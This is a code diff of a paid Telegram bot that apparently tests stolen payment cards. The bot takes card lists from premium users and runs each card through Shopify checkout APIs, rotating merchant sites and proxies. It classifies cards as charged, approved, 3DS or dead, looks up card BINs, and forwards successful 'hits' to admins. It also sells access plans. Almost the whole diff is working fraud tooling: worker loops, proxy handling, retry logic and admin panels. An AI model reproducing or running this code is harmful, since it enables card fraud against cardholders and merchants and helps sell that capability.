-                "◈ /stats       ▸ Bᴏᴛ Sᴛᴀᴛꜱ\n"
-                "◈ /redeem KEY  ▸ Rᴇᴅᴇᴇᴍ ᴋᴇʏ")
-        await _safe_edit(cb, panel("🛠️ Tᴏᴏʟꜱ", body), kb_back("menu_main"))
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_menu_tools: {e}")
-
-@router.callback_query(F.data == "menu_stats")
-async def cb_menu_stats(cb: CallbackQuery):
-    try:
-        tu, tp, tk = db_stats()
-        apis_alive = sum(1 for u in _read_lines(F_APIS) if _api_alive.get(u, True))
-        apis_park  = len(_read_lines(F_APIS)) - apis_alive
-        body = (f"◈ Uꜱᴇʀꜱ   ▸ {tu} (💎 {tp})\n◈ Sɪᴛᴇꜱ   ▸ {len(_read_lines(F_SITES))}\n"
-                f"◈ Pʀᴏxɪᴇꜱ ▸ {len(_read_lines(F_PROXY))}\n"
-                f"◈ Aᴘɪꜱ    ▸ {apis_alive} ᴀʟɪᴠᴇ · {apis_park} ᴘᴀʀᴋᴇᴅ\n"
-                f"◈ Kᴇʏꜱ    ▸ {tk}\n{D2}\n⏱ {ist_now()}")
-        await _safe_edit(cb, panel("📊 Sᴛᴀᴛꜱ", body), kb_back("menu_main"))
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_menu_stats: {e}")
-
-@router.callback_query(F.data == "gate_shopify")
-async def cb_gate_shopify(cb: CallbackQuery):
-    try:
-        uid = cb.from_user.id
-        if not db_is_premium(uid):
-            await cb.answer("🔒 Pʀᴇᴍɪᴜᴍ.", show_alert=True); return
-        st = _user_cards.get(uid, {})
-        if not st.get("cards"):
-            await cb.answer("❌ Nᴏ ᴄᴀʀᴅꜱ. Sᴇɴᴅ /chk ꜰɪʀꜱᴛ.", show_alert=True); return
-        st["gate"] = "shopify"
-        await _safe_edit(cb, panel("🛒 Sɪᴛᴇ Mᴏᴅᴇ", "◈ Cʜᴏᴏꜱᴇ ꜱɪᴛᴇ ꜱᴏᴜʀᴄᴇ:"), kb_site_mode())
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_gate_shopify: {e}")
-
-@router.callback_query(F.data == "site_bot")
-async def cb_site_bot(cb: CallbackQuery):
-    try:
-        uid = cb.from_user.id
-        site = _next_site()
-        if not site:
-            await cb.answer("❌ Nᴏ ʙᴏᴛ ꜱɪᴛᴇꜱ.", show_alert=True); return
-        _user_cards.setdefault(uid, {})["site"] = site
-        await _safe_edit(cb, panel("🌐 Pʀᴏxʏ Mᴏᴅᴇ",
-            f"◈ Sɪᴛᴇ ▸ <code>{site.replace('https://','')}</code>\n◈ Uꜱᴇ ᴘʀᴏxʏ?"),
-            kb_proxy_mode())
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_site_bot: {e}")
-
-@router.callback_query(F.data == "site_custom")
-async def cb_site_custom(cb: CallbackQuery, state: FSMContext):
-    try:
-        await state.set_state(St.awaiting_site)
-        await _safe_edit(cb, panel("🔗 Cᴜꜱᴛᴏᴍ Sɪᴛᴇ",
-            "◈ Sᴇɴᴅ ʏᴏᴜʀ Sʜᴏᴘɪꜰʏ ᴜʀʟ:"))
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_site_custom: {e}")
-
-@router.callback_query(F.data == "site_mode_back")
-async def cb_site_mode_back(cb: CallbackQuery):
-    try:
-        await _safe_edit(cb, panel("🔍 Cʜᴇᴄᴋᴇʀ", "◈ Cʜᴏᴏꜱᴇ ɢᴀᴛᴇ:"), kb_checker())
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_site_mode_back: {e}")
-
-@router.callback_query(F.data.in_({"pxy_yes", "pxy_no"}))
-async def cb_proxy_choice(cb: CallbackQuery):
-    try:
-        uid = cb.from_user.id
-        uname = cb.from_user.username or str(uid)
-        st = _user_cards.get(uid, {})
-        cards = st.get("cards", [])
-        site  = st.get("site", "")
-        gate  = st.get("gate", "shopify")
-        if not cards:
-            await cb.answer("❌ Sᴇꜱꜱɪᴏɴ ᴇxᴘɪʀᴇᴅ. /chk ᴀɢᴀɪɴ.", show_alert=True); return
-        if _bulk_active.get(uid):
-            await cb.answer("⏳ Aʟʀᴇᴀᴅʏ ʀᴜɴɴɪɴɢ. Sᴛᴏᴘ ꜰɪʀꜱᴛ.", show_alert=True); return
-
-        proxy = ""
-        if cb.data == "pxy_yes":
-            px = _read_lines(F_PROXY)
-            if not px:
-                await cb.answer("⚠️ Nᴏ ᴘʀᴏxɪᴇꜱ ᴀᴠᴀɪʟᴀʙʟᴇ.", show_alert=True)
-            else:
-                proxy = random.choice(px)
-
-        await _safe_edit(cb, panel("⏳ Sᴛᴀʀᴛɪɴɢ…",
-            f"◈ Cᴀʀᴅꜱ ▸ {len(cards)}\n◈ Pʀᴏxʏ ▸ {'✅' if proxy else '🚫'}"), kb_stop(uid))
-        await cb.answer()
-
-        # API health check before launching shopify worker
-        try:
-            alive, parked = await _health_all_apis()
-            if alive == 0:
-                await bot.edit_message_text(
-                    panel("❌ Nᴏ Lɪᴠᴇ APIs",
-                          f"◈ Aʟʟ {parked} APIs ᴘᴀʀᴋᴇᴅ.\n◈ Uꜱᴇ /apihealth ᴛᴏ ʀᴇ-ᴘʀᴏʙᴇ."),
-                    chat_id=cb.message.chat.id,
-                    message_id=cb.message.message_id,
-                    reply_markup=kb_back("menu_checker"))
-                return
-        except Exception:
-            pass
-
-        asyncio.create_task(
-            _worker(cb.message.chat.id, cb.message.message_id, uid, uname,
-                    cards, site, proxy)
-        )
-    except Exception as e:
-        log.warning(f"cb_proxy_choice: {e}")
-
-# ══════════════════════════════════════════════════════════════════════════════
-# ADMIN CALLBACKS
-# ══════════════════════════════════════════════════════════════════════════════
-@router.callback_query(F.data == "adm_panel")
-async def cb_adm_panel(cb: CallbackQuery):
-    try:
-        uid = cb.from_user.id
-        if uid not in ADMIN_IDS: await cb.answer("🚫", show_alert=True); return
-        tu, tp, tk = db_stats()
-        apis_alive = sum(1 for u in _read_lines(F_APIS) if _api_alive.get(u, True))
-        apis_park  = len(_read_lines(F_APIS)) - apis_alive
-        body = (f"◈ Uꜱᴇʀꜱ ▸ {tu}  ◈ Sɪᴛᴇꜱ ▸ {len(_read_lines(F_SITES))}\n"
-                f"◈ Pʀᴏxɪᴇꜱ ▸ {len(_read_lines(F_PROXY))}  ◈ Aᴘɪꜱ ▸ {apis_alive} ᴀʟɪᴠᴇ · {apis_park} ᴘᴀʀᴋᴇᴅ")
-        await _safe_edit(cb, panel("👑 Aᴅᴍɪɴ Pᴀɴᴇʟ", body), kb_admin())
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_adm_panel: {e}")
-
-@router.callback_query(F.data == "adm_users")
-async def cb_adm_users(cb: CallbackQuery):
-    try:
-        if cb.from_user.id not in ADMIN_IDS: await cb.answer("🚫", show_alert=True); return
-        rows = db_all_users()
-        lines = []; now = int(time.time())
-        for r in rows:
-            exp = ""
-            if r["expires"]:
-                rem = r["expires"] - now
-                exp = f" ({rem//86400}d)" if rem > 0 else " (exp)"
-            lines.append(f"◈ <code>{r['uid']}</code> @{r['username'] or '?'} [{r['plan']}{exp}]")
-        await _safe_edit(cb, panel(f"👥 Uꜱᴇʀꜱ ({len(rows)})", "\n".join(lines) or "none"), kb_back("adm_panel"))
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_adm_users: {e}")
-
-@router.callback_query(F.data == "adm_keys")
-async def cb_adm_keys(cb: CallbackQuery):
-    try:
-        if cb.from_user.id not in ADMIN_IDS: await cb.answer("🚫", show_alert=True); return
-        rows = db_recent_keys(30)
-        lines = []
-        for r in rows:
-            with dbc() as c:
-                used = c.execute("SELECT COUNT(*) FROM key_redeems WHERE key=?", (r["key"],)).fetchone()[0]
-            lines.append(f"◈ <code>{r['key']}</code> {r['plan']} {r['days']}d [{used}/{r['max_users']}]")
-        await _safe_edit(cb, panel(f"🔑 Kᴇʏꜱ ({len(rows)})", "\n".join(lines) or "none"), kb_back("adm_panel"))
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_adm_keys: {e}")
-
-@router.callback_query(F.data == "adm_proxies")
-async def cb_adm_proxies(cb: CallbackQuery):
-    try:
-        if cb.from_user.id not in ADMIN_IDS: await cb.answer("🚫", show_alert=True); return
-        px = _read_lines(F_PROXY)
-        lines = [f"◈ <code>{p}</code>" for p in px[:20]]
-        if len(px) > 20: lines.append(f"◈ …ᴀɴᴅ {len(px)-20} ᴍᴏʀᴇ")
-        await _safe_edit(cb, panel(f"🌐 Pʀᴏxɪᴇꜱ ({len(px)} ᴀʟɪᴠᴇ)", "\n".join(lines) or "◈ Nᴏɴᴇ"), kb_back("adm_panel"))
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_adm_proxies: {e}")
-
-@router.callback_query(F.data == "adm_sites")
-async def cb_adm_sites(cb: CallbackQuery):
-    try:
-        if cb.from_user.id not in ADMIN_IDS: await cb.answer("🚫", show_alert=True); return
-        sites = _read_lines(F_SITES)
-        lines = [f"◈ <code>{s.replace('https://','')}</code>" for s in sites[:20]]
-        if len(sites) > 20: lines.append(f"◈ …ᴀɴᴅ {len(sites)-20} ᴍᴏʀᴇ")
-        await _safe_edit(cb, panel(f"🔗 Sɪᴛᴇꜱ ({len(sites)})", "\n".join(lines) or "◈ Nᴏɴᴇ"), kb_back("adm_panel"))
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_adm_sites: {e}")
-
-@router.callback_query(F.data == "adm_apis")
-async def cb_adm_apis(cb: CallbackQuery):
-    try:
-        if cb.from_user.id not in ADMIN_IDS: await cb.answer("🚫", show_alert=True); return
-        urls = _read_lines(F_APIS)
-        alive = [u for u in urls if _api_alive.get(u, True)]
-        parked = [u for u in urls if not _api_alive.get(u, True)]
-        lines = []
-        for u in alive[:10]:
-            lines.append(f"✅ <code>{u.replace('https://','')}</code>")
-        if len(alive) > 10: lines.append(f"◈ …+{len(alive)-10} ᴀʟɪᴠᴇ")
-        if parked:
-            lines.append(D2)
-            for u in parked[:6]:
-                lines.append(f"❌ <code>{u.replace('https://','')}</code> (fails {_api_fails.get(u,0)})")
-            if len(parked) > 6: lines.append(f"◈ …+{len(parked)-6} ᴘᴀʀᴋᴇᴅ")
-        body = "\n".join(lines) or "◈ Nᴏɴᴇ"
-        body += f"\n{D2}\n◈ /apihealth · /delapi parked"
-        await _safe_edit(cb, panel(f"📡 Aᴘɪꜱ ({len(alive)} ᴀʟɪᴠᴇ · {len(parked)} ᴘᴀʀᴋᴇᴅ)", body), kb_back("adm_panel"))
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_adm_apis: {e}")
-
-@router.callback_query(F.data == "adm_bc")
-async def cb_adm_bc(cb: CallbackQuery):
-    try:
-        if cb.from_user.id not in ADMIN_IDS: await cb.answer("🚫", show_alert=True); return
-        await _safe_edit(cb, panel("📢 Bʀᴏᴀᴅᴄᴀꜱᴛ",
-            "◈ Rᴇᴘʟʏ ᴛᴏ ᴀɴʏ ᴍᴇꜱꜱᴀɢᴇ ᴡɪᴛʜ <code>/broadcast</code>"))
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_adm_bc: {e}")
-
-@router.callback_query(F.data == "adm_health")
-async def cb_adm_health(cb: CallbackQuery):
-    try:
-        if cb.from_user.id not in ADMIN_IDS: await cb.answer("🚫", show_alert=True); return
-        await cb.answer("🩺 Pʀᴏʙɪɴɢ…")
-        asyncio.create_task(_health_all_apis(notify_cid=cb.message.chat.id))
-    except Exception as e:
-        log.warning(f"cb_adm_health: {e}")
-
-@router.callback_query(F.data == "adm_sweep")
-async def cb_adm_sweep(cb: CallbackQuery):
-    try:
-        if cb.from_user.id not in ADMIN_IDS: await cb.answer("🚫", show_alert=True); return
-        await cb.answer("🔄 Sᴡᴇᴇᴘɪɴɢ…")
-        asyncio.create_task(_sweep_proxies(notify_cid=cb.message.chat.id))
-    except Exception as e:
-        log.warning(f"cb_adm_sweep: {e}")
-
-# ══════════════════════════════════════════════════════════════════════════════
-# WORKER — Shopify only, 3x retry on error cards
-# ══════════════════════════════════════════════════════════════════════════════
-async def _check_one_card(card, site, proxy, stop_ev):
-    card_site = _next_site() or site
-    res = await call_shopify(card, card_site, proxy, stop=stop_ev)
-    kind = classify(res)
-    return kind, res.get("Response","?"), card_site, res
-
-async def _worker(cid, mid, uid, uname, cards, site, proxy):
-    total = len(cards)
-    _bulk_active[uid] = True
-    _bulk_stop[uid]   = threading.Event()
-    stop_ev           = _bulk_stop[uid]
-    db_session_init(uid, cid, mid)
-    db_add_usage(uid, total > 1, total)
-
-    if not any(_api_alive.get(u, True) for u in _read_lines(F_APIS)):
-        try:
-            await bot.edit_message_text(
-                panel("❌ Nᴏ Lɪᴠᴇ APIs", "◈ Uꜱᴇ /apihealth ᴛᴏ ʀᴇ-ᴘʀᴏʙᴇ."),
-                chat_id=cid, message_id=mid, reply_markup=kb_back("menu_checker"))
-        except Exception: pass
-        _bulk_active[uid] = False
-        return
-
-    charged_r, approved_r, threeds_r, dead_r, error_r = [], [], [], [], []
-    last_cc = last_resp = "—"
-    last_site = site or "—"
-    last_price = None
-    last_currency = ""
-    sem = asyncio.Semaphore(MAX_THREADS)
-
-    async def _edit(text, markup=None):
-        try:
-            await bot.edit_message_text(text, chat_id=cid, message_id=mid, reply_markup=markup)
-        except Exception: pass
-
-    task_set = set()
-    _running_tasks[uid] = task_set
-
-    async def _one(card, idx):
-        nonlocal last_cc, last_resp, last_site, last_price, last_currency
-        if stop_ev.is_set(): return
-        try:
-            kind = "error"; resp = "?"; card_site = site or "—"; res = {}
-            for attempt in range(ERROR_RETRY_COUNT):
-                if stop_ev.is_set(): return
-                async with sem:
-                    if stop_ev.is_set(): return
-                    try:
-                        kind, resp, card_site, res = await _check_one_card(
-                            card, site, proxy, stop_ev)
-                    except Exception as e:
-                        log.warning(f"check_one crash: {e}")
-                        kind, resp, card_site, res = "error", "NET_ERROR", site, {}
-                if kind != "error":
-                    break
-                if attempt < ERROR_RETRY_COUNT - 1:
-                    await asyncio.sleep(ERROR_RETRY_DELAY)
-
-            if stop_ev.is_set(): return
-
-            num = card.split("|")[0]
-            bin_info = ""
-            if kind in ("charged", "approved", "threeds"):
-                try: bin_info = await _lookup_bin(num[:6])
-                except Exception: bin_info = ""
-
-            last_cc = card; last_resp = resp; last_site = card_site
-            price_val = res.get("Price")
-            curr_val  = res.get("Currency", "") or ""
-            last_price = price_val
-            last_currency = curr_val
-
-            price_tag   = _fmt_price(price_val, curr_val)
-            entry_tail  = f"{price_tag} | {bin_info}" if price_tag else bin_info
-
-            if kind == "charged":
-                db_session_tick(uid, "charged")
-                charged_r.append(f"{card} | {card_site} | {resp} | {entry_tail}")
-            elif kind == "approved":
-                db_session_tick(uid, "approved")
-                approved_r.append(f"{card} | {card_site} | {resp} | {entry_tail}")
-            elif kind == "threeds":
-                db_session_tick(uid, "threeds")
-                threeds_r.append(f"{card} | {card_site} | {resp}")
-            elif kind == "error":
-                db_session_tick(uid, "errors")
-                error_r.append(f"{card} | {resp} (after {ERROR_RETRY_COUNT} retries)")
-            else:
-                db_session_tick(uid, "dead")
-                dead_r.append(f"{card} | {resp}")
-
-            s = db_session_get(uid)
-            if s and (idx % 5 == 0 or kind in ("charged", "approved", "threeds")):
-                await _edit(build_dashboard(uname, uid, total, idx+1, s,
-                                           last_cc, last_resp, last_site,
-                                           gate="SHOPIFY",
-                                           last_price=last_price,
-                                           last_currency=last_currency), kb_stop(uid))
-
-            if kind in ("charged", "approved"):
-                hit = build_hit(uname, uid, card, res, kind, bin_info, gate="Shopify")
-                try: await bot.send_message(cid, hit)
-                except Exception: pass
-                if kind == "charged":
-                    for aid in ADMIN_IDS:
-                        if aid != uid:
-                            try: await bot.send_message(aid, hit)
-                            except Exception: pass
-        except asyncio.CancelledError:
-            return
-        except Exception as e:
-            log.warning(f"worker task err: {e}")
-
-    tasks = []
-    for i, c in enumerate(cards):
-        if stop_ev.is_set(): break
-        t = asyncio.create_task(_one(c, i))
-        task_set.add(t)
-        tasks.append(t)
-
-    try:
-        await asyncio.gather(*tasks, return_exceptions=True)
-    except asyncio.CancelledError:
-        for t in tasks:
-            try: t.cancel()
+        def edit(t, mk=None):
+            try: bot.edit_message_text(t, cid, mid, reply_markup=mk, parse_mode="HTML")
+            except Exception: pass
+        def ans(t="", alert=False):
+            try: bot.answer_callback_query(call.id, t, show_alert=alert)
             except Exception: pass
 
-    stopped = stop_ev.is_set()
-    _bulk_active[uid] = False
-    db_session_close(uid)
-    _running_tasks.pop(uid, None)
+        if data == "noop": ans(); return
 
-    s = db_session_get(uid)
-    checked = s["checked"] if s else 0
-    if s:
-        await _edit(build_dashboard(uname, uid, total, checked, s,
-                                    last_cc, last_resp, last_site,
-                                    gate="SHOPIFY",
-                                    last_price=last_price,
-                                    last_currency=last_currency), kb_done())
-
-    if checked > 1:
-        txt = build_results_file(
-            uname, uid, total, s["start_ts"] if s else int(time.time()),
-            charged_r, approved_r, threeds_r, dead_r, error_r,
-            gate="Shopify")
-        if stopped:
-            txt = f"--- STOPPED BY USER ({checked}/{total} checked) ---\n\n" + txt
-        fname = f"results_shopify_{datetime.now(IST).strftime('%Y%m%d_%H%M%S')}.txt"
-        try:
-            await bot.send_document(cid, BufferedInputFile(txt.encode(), filename=fname),
-                                    caption=panel("📄 Rᴇꜱᴜʟᴛꜱ",
-                                        f"◈ Tᴏᴛᴀʟ    ▸ {total}\n"
-                                        f"◈ Cʜᴇᴄᴋᴇᴅ  ▸ {checked}\n"
-                                        f"◈ Cʜᴀʀɢᴇᴅ  ▸ {len(charged_r)}\n"
-                                        f"◈ Aᴘᴘʀᴏᴠᴇᴅ ▸ {len(approved_r)}\n"
-                                        f"◈ 3Dꜱ       ▸ {len(threeds_r)}\n"
-                                        f"◈ Dᴇᴀᴅ      ▸ {len(dead_r)}\n"
-                                        f"◈ Eʀʀᴏʀꜱ   ▸ {len(error_r)}"))
-        except Exception as e: log.warning(f"results send: {e}")
-
-    _bulk_stop.pop(uid, None)
-
-# ══════════════════════════════════════════════════════════════════════════════
-# SWEEP + HEALTH LOOPS
-# ══════════════════════════════════════════════════════════════════════════════
-async def _sweep_proxies(notify_cid: int = 0):
-    try:
-        all_px = _read_lines(F_PROXY)
-        if not all_px:
-            if notify_cid:
-                try: await bot.send_message(notify_cid, panel("⚠️ Sᴡᴇᴇᴘ", "◈ Nᴏ ᴘʀᴏxɪᴇꜱ ꜰᴏᴜɴᴅ."))
-                except Exception: pass
+        if data.startswith("stop_"):
+            target = int(data.split("_")[1])
+            if uid != target and uid not in ADMIN_IDS: ans("🚫", True); return
+            ev = _bulk_stop.get(target)
+            if ev and _bulk_active.get(target):
+                ev.set(); ans("⛔ Sᴛᴏᴘᴘɪɴɢ…")
+            else: ans("Nᴏ ᴀᴄᴛɪᴠᴇ ᴄʜᴇᴄᴋ", True)
             return
+
+        if data == "menu_main":
+            body = f"◈ Uꜱᴇʀ ▸ @{uname}\n◈ Pʟᴀɴ ▸ {db_plan_label(uid)}"
+            edit(panel(f"⚡ {BOT_NAME}", body, "Sᴇʟᴇᴄᴛ ᴀɴ ᴏᴘᴛɪᴏɴ"), kb_main(uid))
+
+        elif data == "menu_checker":
+            if not db_is_premium(uid): ans("🔒 Pʀᴇᴍɪᴜᴍ", True); return
+            edit(panel("🔍 Cʜᴇᴄᴋᴇʀ", "/chk cc|mm|yy|cvv\n/chk (reply .txt)\n/bulk chunk 10k"), kb_checker())
+
+        elif data == "menu_buy":
+            edit(panel("💎 Pʟᴀɴꜱ", "$7 → 7ᴅ\n$15 → 1M\n$35 → 3M\n\nCᴏɴᴛᴀᴄᴛ " + OWNER_TG,
+                f"🤖 {BOT_NAME}"),
+                types.InlineKeyboardMarkup([
+                    [Btn("💎 Bᴜʏ", style="success", url=f"https://t.me/{OWNER_TG.lstrip('@')}")],
+                    [Btn("🔙 Bᴀᴄᴋ", style="danger", callback_data="menu_main")]
+                ]))
+
+        elif data == "menu_tools":
+            edit(panel("🛠️ Tᴏᴏʟꜱ", "/bin 123456 — Bɪɴ\n/mykey — Mʏ Kᴇʏꜱ\n/stats — Bᴏᴛ Sᴛᴀᴛꜱ"),
+                 kb_back())
+
+        elif data == "menu_stats":
+            tu, tp, tk = db_stats()
+            a_a = sum(1 for u in _read_lines(F_APIS) if _api_alive.get(u, True))
+            body = (f"Uꜱᴇʀꜱ {tu} (💎{tp})\nSɪᴛᴇꜱ {len(_read_lines(F_SITES))}\n"
+                    f"Pʀᴏxɪᴇꜱ {len(_read_lines(F_PROXY))}\nAᴘɪꜱ {a_a}/{len(_read_lines(F_APIS))}\nKᴇʏꜱ {tk}")
+            edit(panel("📊 Sᴛᴀᴛꜱ", body), kb_back())
+
+        elif data == "gate_shopify":
+            if not db_is_premium(uid): ans("🔒", True); return
+            st = _user_state.get(uid, {})
+            if not st.get("cards"): ans("Nᴏ ᴄᴀʀᴅꜱ", True); return
+            edit(panel("🛒 Sɪᴛᴇ", "Cʜᴏᴏꜱᴇ:"), kb_site())
+
+        elif data == "site_bot":
+            site = _next_site()
+            if not site: ans("Nᴏ ꜱɪᴛᴇꜱ", True); return
+            _user_state.setdefault(uid, {})["site"] = site
+            edit(panel("🌐 Pʀᴏxʏ", f"Sɪᴛᴇ: {site.replace('https://','')}\nUsᴇ ᴘʀᴏxʏ?"), kb_proxy())
+
+        elif data == "site_custom":
+            _user_state.setdefault(uid, {})["awaiting_site"] = True
+            edit(panel("🔗 Cᴜꜱᴛᴏᴍ Sɪᴛᴇ", "Sᴇɴᴅ ᴜʀʟ:"))
+
+        elif data == "site_mode_back":
+            edit(panel("🔍 Cʜᴇᴄᴋᴇʀ", "Cʜᴏᴏꜱᴇ:"), kb_checker())
+
+        elif data in ("pxy_yes", "pxy_no"):
+            st = _user_state.get(uid, {})
+            cards = st.get("cards", [])
+            site  = st.get("site", "")
+            if not cards: ans("Sᴇꜱꜱɪᴏɴ ᴇxᴘɪʀᴇᴅ. /chk", True); return
+            if _bulk_active.get(uid): ans("Rᴜɴɴɪɴɢ", True); return
+            proxy = random.choice(_read_lines(F_PROXY)) if (data == "pxy_yes" and _read_lines(F_PROXY)) else ""
+            edit(panel("⏳ Sᴛᴀʀᴛɪɴɢ…",
+                f"Cᴀʀᴅꜱ {len(cards)}\nPʀᴏxʏ {'✅' if proxy else '🚫'}"), kb_stop(uid))
+            ans()
+
+            # fire worker in a fresh thread — telebot pattern, loop never blocks
+            threading.Thread(
+                target=lambda: asyncio.run(_worker(cid, mid, uid, uname, cards, site, proxy)),
+                daemon=True
+            ).start()
+
+        elif data == "adm_panel":
+            if uid not in ADMIN_IDS: ans("🚫", True); return
+            tu, tp, tk = db_stats()
+            body = f"Uꜱᴇʀꜱ {tu}\nSɪᴛᴇꜱ {len(_read_lines(F_SITES))}\nPʀᴏxɪᴇꜱ {len(_read_lines(F_PROXY))}"
+            edit(panel("👑 Aᴅᴍɪɴ", body), kb_admin())
+
+        elif data == "adm_users":
+            if uid not in ADMIN_IDS: ans("🚫", True); return
+            rows = db_all_users()
+            L = [f"<code>{r['uid']}</code> @{r['username'] or '?'} [{r['plan']}]" for r in rows]
+            edit(panel(f"👥 Uꜱᴇʀꜱ ({len(rows)})", "\n".join(L) or "none"), kb_back("adm_panel"))
+
+        elif data == "adm_sites":
+            if uid not in ADMIN_IDS: ans("🚫", True); return
+            s = _read_lines(F_SITES)
+            L = [f"<code>{x.replace('https://','')}</code>" for x in s[:20]]
+            edit(panel(f"🔗 Sɪᴛᴇꜱ ({len(s)})", "\n".join(L) or "none"), kb_back("adm_panel"))
+
+        elif data == "adm_apis":
+            if uid not in ADMIN_IDS: ans("🚫", True); return
+            urls = _read_lines(F_APIS)
+            a = [u for u in urls if _api_alive.get(u, True)]
+            p = [u for u in urls if not _api_alive.get(u, True)]
+            L = [f"✅ {u.replace('https://','')}" for u in a[:10]]
+            if p: L.append(D2); L += [f"❌ {u.replace('https://','')}" for u in p[:6]]
+            edit(panel(f"📡 Aᴘɪꜱ ({len(a)}/{len(urls)})", "\n".join(L) or "none"), kb_back("adm_panel"))
+
+        elif data == "adm_proxies":
+            if uid not in ADMIN_IDS: ans("🚫", True); return
+            p = _read_lines(F_PROXY)
+            L = [f"<code>{x}</code>" for x in p[:20]]
+            edit(panel(f"🌐 Pʀᴏxɪᴇꜱ ({len(p)})", "\n".join(L) or "none"), kb_back("adm_panel"))
+
+        elif data == "adm_bc":
+            if uid not in ADMIN_IDS: ans("🚫", True); return
+            edit(panel("📢 Bʀᴏᴀᴅᴄᴀꜱᴛ", "Rᴇᴘʟʏ ᴛᴏ ᴍꜱɢ ᴡɪᴛʜ /broadcast"), kb_back("adm_panel"))
+
+        elif data == "adm_sweep":
+            if uid not in ADMIN_IDS: ans("🚫", True); return
+            ans("🔄")
+            threading.Thread(target=lambda: asyncio.run(_sweep()), daemon=True).start()
+
+        ans()
+    except Exception as e:
+        log.warning(f"cb: {e}")
+
+# ── worker ───────────────────────────────────────────────────────────────────
+async def _worker(cid, mid, uid, uname, cards, site, proxy):
+    try:
+        total = len(cards)
+        _bulk_active[uid] = True
+        _bulk_stop[uid]   = threading.Event()
+        stop = _bulk_stop[uid]
+        db_session_init(uid, cid, mid)
+
+        charged, approved, threeds, dead, errors = [], [], [], [], []
+        last_cc = last_resp = "—"
+        last_site = site or "—"
+        last_price = None; last_curr = ""
+        sem = asyncio.Semaphore(MAX_THREADS)
+
+        async def _one(card, idx):
+            nonlocal last_cc, last_resp, last_site, last_price, last_curr
+            if stop.is_set(): return
+            kind = "error"; resp = "?"; res = {}; card_site = site or "—"
+            try:
+                for attempt in range(ERROR_RETRY_COUNT):
+                    if stop.is_set(): return
+                    async with sem:
+                        if stop.is_set(): return
+                        card_site = _next_site() or site
+                        res = await call_shopify(card, card_site, proxy, stop)
+                        kind = classify(res)
+                        resp = res.get("Response", "?")
+                    if kind != "error": break
+                    if attempt < ERROR_RETRY_COUNT - 1:
+                        await asyncio.sleep(ERROR_RETRY_DELAY)
+            except Exception as e:
+                log.warning(f"check: {e}")
+
+            if stop.is_set(): return
+            num = card.split("|")[0]
+            binf = await _lookup_bin(num[:6]) if kind in ("charged","approved","threeds") else ""
+            last_cc = card; last_resp = resp; last_site = card_site
+            last_price = res.get("Price"); last_curr = res.get("Currency","")
+
+            pt = _fmt_price(last_price, last_curr)
+            tail = f"{pt} | {binf}".strip(" |") if binf else pt
+
+            if kind == "charged":
+                db_session_tick(uid, "charged"); charged.append(f"{card} | {card_site} | {resp} | {tail}")
+            elif kind == "approved":
+                db_session_tick(uid, "approved"); approved.append(f"{card} | {card_site} | {resp} | {tail}")
+            elif kind == "threeds":
+                db_session_tick(uid, "threeds"); threeds.append(f"{card} | {resp}")
+            elif kind == "error":
+                db_session_tick(uid, "errors"); errors.append(f"{card} | {resp} (3x retry)")
+            else:
+                db_session_tick(uid, "dead"); dead.append(f"{card} | {resp}")
+
+            s = db_session_get(uid)
+            if s and (idx % 5 == 0 or kind in ("charged","approved","threeds")):
+                try:
+                    bot.edit_message_text(
+                        build_dashboard(uname, uid, total, idx+1, s, last_cc, last_resp,
+                                        last_site, last_price, last_curr),
+                        cid, mid, reply_markup=kb_stop(uid), parse_mode="HTML")
+                except Exception: pass
+
+            if kind in ("charged","approved"):
+                try: bot.send_message(cid, build_hit(uname, uid, card, res, kind, binf),
+                                      parse_mode="HTML")
+                except Exception: pass
+
+        tasks = [asyncio.create_task(_one(c, i)) for i, c in enumerate(cards)]
+        await asyncio.gather(*tasks, return_exceptions=True)
+
+        _bulk_active[uid] = False
+        db_session_close(uid)
+        s = db_session_get(uid)
+        checked = s["checked"] if s else 0
+        try:
+            bot.edit_message_text(
+                build_dashboard(uname, uid, total, checked, s, last_cc, last_resp,
+                                last_site, last_price, last_curr),
+                cid, mid, reply_markup=kb_done(), parse_mode="HTML")
+        except Exception: pass
+
+        if checked > 1:
+            txt = build_results(uname, uid, total, s["start_ts"] if s else int(time.time()),
+                                charged, approved, threeds, dead, errors)
+            if stop.is_set():
+                txt = f"--- STOPPED ({checked}/{total}) ---\n\n" + txt
+            try:
+                bot.send_document(cid, io.BytesIO(txt.encode()),
+                    visible_file_name=f"results_{datetime.now(IST).strftime('%Y%m%d_%H%M%S')}.txt",
+                    caption=panel("📄 Rᴇꜱᴜʟᴛꜱ",
+                        f"Tᴏᴛᴀʟ {total}\nCʜᴀʀɢᴇᴅ {len(charged)}\nAᴘᴘʀᴏᴠᴇᴅ {len(approved)}\n"
+                        f"3Dꜱ {len(threeds)}\nDᴇᴀᴅ {len(dead)}\nEʀʀᴏʀꜱ {len(errors)}"),
+                    parse_mode="HTML")
+            except Exception as e: log.warning(f"send doc: {e}")
+
+        _bulk_stop.pop(uid, None)
+    except Exception as e:
+        log.error(f"worker crash: {e}")
+        _bulk_active[uid] = False
+
+# ── health + sweep ───────────────────────────────────────────────────────────
+async def _health_all():
+    try:
+        urls = _read_lines(F_APIS)
+        sem = asyncio.Semaphore(20)
+        async def _one(u):
+            async with sem:
+                for path in ("/health", "/shopii/health"):
+                    try:
+                        async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=8)) as s:
+                            async with s.get(u.rstrip("/") + path) as r:
+                                if 200 <= r.status < 300: return True
+                    except Exception: continue
+                return False
+        results = await asyncio.gather(*[_one(u) for u in urls], return_exceptions=True)
+        for u, ok in zip(urls, results):
+            if isinstance(ok, bool):
+                _api_alive[u] = ok
+                if ok: _api_fails[u] = 0
+                else:  _api_fails[u] = _api_fails.get(u,0)+1
+        _refresh_api()
+    except Exception as e: log.warning(f"health: {e}")
+
+async def _sweep():
+    try:
+        px = _read_lines(F_PROXY)
+        if not px: return
